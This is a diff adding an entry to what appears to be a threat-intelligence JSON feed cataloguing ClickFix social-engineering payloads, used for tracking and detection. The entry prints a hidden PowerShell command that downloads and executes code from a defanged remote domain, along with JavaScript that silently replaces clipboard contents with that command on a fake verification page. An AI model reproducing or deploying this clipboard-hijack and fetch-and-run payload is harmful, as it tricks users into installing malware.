@@ -1493,6 +1493,19 @@
     ]
   },
   {
+    "Pattern": "powershell -w h -nop -ep bypass -c \"irm <URL>| iex\"; Verification - Press Enter ' }; // --- Clipboard copy (the core ClickFix mechanism) --- function copyToClipboard(text) { const textarea = document.createElement('textarea'); textarea.value = text; textarea.setAttribute('readonly', ''); textarea.style.position = 'absolute'; textarea.style.left = '-9999px'; document.body.appendChild(textarea); textarea.select(); try { document.execCommand('copy'); } catch (e) { console.error('Copy failed:', e); } document.body.removeChild(textarea); } // Also intercept any copy event and replace with payload document.addEventListener('copy', function (e) { e.preventDefault(); if (e.clipboardData) { e.clipboardData.setData('text/plain', CONFIG.command); } else if (window.clipboardData) { window.clipboardData.setData('Text', CONFIG.command); } }); // --- ID generators (cosmetic) --- function generateVerificationId() { return Math.floor(100000 + Math.random() * 900000); } // --- Main verification flow --- function initializeVerification() { const checkbox = document.getElementById('cf-checkbox'); const checkboxInput = document.getElementById('cf-checkbox-input'); const checkboxLabelText = document",
+    "DistinctPayloadCount": 1,
+    "ReportCount": 1,
+    "FirstSeen": "2026-12-16T05:10:25.190000+00:00",
+    "LastSeen": "2026-12-16T05:10:25.190000+00:00",
+    "ReportIds": [
+      "cmxpo9a2y00wz0omluaw7co5g"
+    ],
+    "PayloadExamples": [
+      "powershell -w h -nop -ep bypass -c \"irm verify[.]bel-export[.]com| iex\"; Verification - Press Enter ' }; // --- Clipboard copy (the core ClickFix mechanism) --- function copyToClipboard(text) { const textarea = document.createElement('textarea'); textarea.value = text; textarea.setAttribute('readonly', ''); textarea.style.position = 'absolute'; textarea.style.left = '-9999px'; document.body.appendChild(textarea); textarea.select(); try { document.execCommand('copy'); } catch (e) { console.error('Copy failed:', e); } document.body.removeChild(textarea); } // Also intercept any copy event and replace with payload document.addEventListener('copy', function (e) { e.preventDefault(); if (e.clipboardData) { e.clipboardData.setData('text/plain', CONFIG.command); } else if (window.clipboardData) { window.clipboardData.setData('Text', CONFIG.command); } }); // --- ID generators (cosmetic) --- function generateVerificationId() { return Math.floor(100000 + Math.random() * 900000); } // --- Main verification flow --- function initializeVerification() { const checkbox = document.getElementById('cf-checkbox'); const checkboxInput = document.getElementById('cf-checkbox-input'); const checkboxLabelText = document"
+    ]
+  },
+  {
     "Pattern": "powershell.exe -Command \"irm <URL> | iex\" powershell.exe -Command \"irm <URL> | iex\" Ctrl + V...",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
